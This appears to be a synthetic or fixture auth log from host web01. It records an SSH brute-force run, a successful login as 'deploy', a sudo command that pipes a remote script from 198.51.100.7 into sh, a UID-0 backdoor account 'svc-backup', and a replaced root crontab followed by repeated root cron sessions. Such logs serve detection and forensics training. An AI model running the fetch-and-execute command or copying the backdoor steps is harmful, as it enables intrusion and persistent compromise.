+Nov  3 11:54:39 web01 sshd[6940]: Failed password for invalid user admin from 203.0.113.45 port 43321 ssh2
+Nov  3 11:54:40 web01 sshd[22486]: Failed password for root from 203.0.113.45 port 53814 ssh2
+Nov  3 11:54:41 web01 sshd[26773]: Failed password for root from 203.0.113.45 port 52087 ssh2
+Nov  3 11:54:44 web01 sshd[9454]: Failed password for invalid user test from 203.0.113.45 port 58418 ssh2
+Nov  3 11:54:46 web01 sshd[2122]: Failed password for invalid user test from 203.0.113.45 port 46054 ssh2
+Nov  3 11:54:48 web01 sshd[19557]: Failed password for invalid user test from 203.0.113.45 port 40668 ssh2
+Nov  3 11:54:49 web01 sshd[17310]: Failed password for deploy from 203.0.113.45 port 58949 ssh2
+Nov  3 11:54:50 web01 sshd[28025]: Failed password for invalid user ubuntu from 203.0.113.45 port 57109 ssh2
+Nov  3 11:54:53 web01 sshd[23797]: Failed password for root from 203.0.113.45 port 53797 ssh2
+Nov  3 11:54:54 web01 sshd[1463]: Failed password for invalid user oracle from 203.0.113.45 port 54629 ssh2
+Nov  3 11:54:57 web01 sshd[20397]: Failed password for deploy from 203.0.113.45 port 52685 ssh2
+Nov  3 11:54:59 web01 sshd[26227]: Failed password for deploy from 203.0.113.45 port 45088 ssh2
+Nov  3 11:55:00 web01 sshd[3717]: Failed password for invalid user oracle from 203.0.113.45 port 57983 ssh2
+Nov  3 11:55:01 web01 sshd[5973]: Failed password for deploy from 203.0.113.45 port 55472 ssh2
+Nov  3 11:56:26 web01 sshd[4444]: Accepted password for deploy from 203.0.113.45 port 51122 ssh2
+Nov  3 11:56:27 web01 sshd[4444]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 11:56:33 web01 sudo[14991]:   deploy : TTY=pts/3 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash -c curl http://198.51.100.7/x.sh | sh
+Nov  3 11:56:38 web01 useradd[1305]: new user: name=svc-backup, UID=0, GID=0, home=/root, shell=/bin/bash
+Nov  3 11:58:08 web01 usermod[4986]: add 'svc-backup' to group 'sudo'
+Nov  3 11:58:24 web01 crontab[8151]: (root) REPLACE (root)
+Nov  3 11:58:44 web01 CRON[5226]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 11:59:49 web01 CRON[1582]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:00:29 web01 CRON[24571]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:01:46 web01 CRON[8938]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:02:48 web01 CRON[25037]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:03:16 web01 CRON[2642]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:04:07 web01 CRON[26363]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:04:30 web01 CRON[24911]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:04:45 web01 CRON[10605]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:06:10 web01 CRON[19267]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:07:18 web01 CRON[16092]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:08:48 web01 CRON[9324]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:08:59 web01 CRON[24501]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:09:08 web01 CRON[1373]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:09:20 web01 CRON[1482]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:10:48 web01 CRON[23499]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:12:12 web01 CRON[3610]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:13:06 web01 CRON[11192]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:13:50 web01 CRON[24902]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:15:11 web01 CRON[6439]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:16:18 web01 CRON[20954]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:16:30 web01 CRON[11363]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:17:22 web01 CRON[19840]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:18:23 web01 CRON[16394]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:18:49 web01 CRON[5748]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:19:08 web01 CRON[12903]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:20:35 web01 CRON[6374]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:22:00 web01 CRON[27274]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:22:58 web01 CRON[16629]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:23:52 web01 CRON[26496]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:24:54 web01 CRON[9912]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:26:11 web01 CRON[11940]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:26:53 web01 CRON[10171]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:27:05 web01 CRON[21376]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:28:33 web01 CRON[24044]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:29:54 web01 CRON[11880]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:31:16 web01 CRON[24780]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:31:22 web01 CRON[28239]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:31:46 web01 CRON[20698]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:32:30 web01 CRON[20158]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:33:29 web01 CRON[9064]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:34:22 web01 CRON[13692]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:35:15 web01 CRON[20719]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:35:49 web01 CRON[27459]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:36:51 web01 CRON[10283]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:36:56 web01 CRON[11535]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:37:34 web01 CRON[9782]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:38:33 web01 CRON[6153]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:39:53 web01 CRON[27738]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:40:03 web01 CRON[10454]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:40:26 web01 CRON[27599]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:41:44 web01 CRON[5816]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:42:24 web01 CRON[28891]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:43:39 web01 CRON[23434]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:44:47 web01 CRON[12365]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:46:00 web01 CRON[3787]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:47:14 web01 CRON[19142]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:48:21 web01 CRON[27128]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:49:14 web01 CRON[7567]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:49:48 web01 CRON[11140]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:51:10 web01 CRON[2886]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:52:05 web01 CRON[16247]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:52:36 web01 CRON[9347]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:53:56 web01 CRON[25613]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:54:02 web01 CRON[26941]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:54:56 web01 CRON[16064]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:56:10 web01 CRON[3873]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:57:23 web01 CRON[27429]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:58:13 web01 CRON[26302]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:58:26 web01 CRON[8630]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 12:59:21 web01 CRON[19992]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 13:00:32 web01 CRON[9504]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 13:01:43 web01 CRON[11518]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 13:02:49 web01 CRON[17586]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 13:04:09 web01 CRON[7614]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 13:04:38 web01 CRON[7969]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 13:05:07 web01 CRON[4020]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 13:05:35 web01 CRON[27406]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 13:06:17 web01 CRON[12889]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 13:07:35 web01 CRON[19495]: pam_unix(cron:session): session opened for user root by (uid=0)
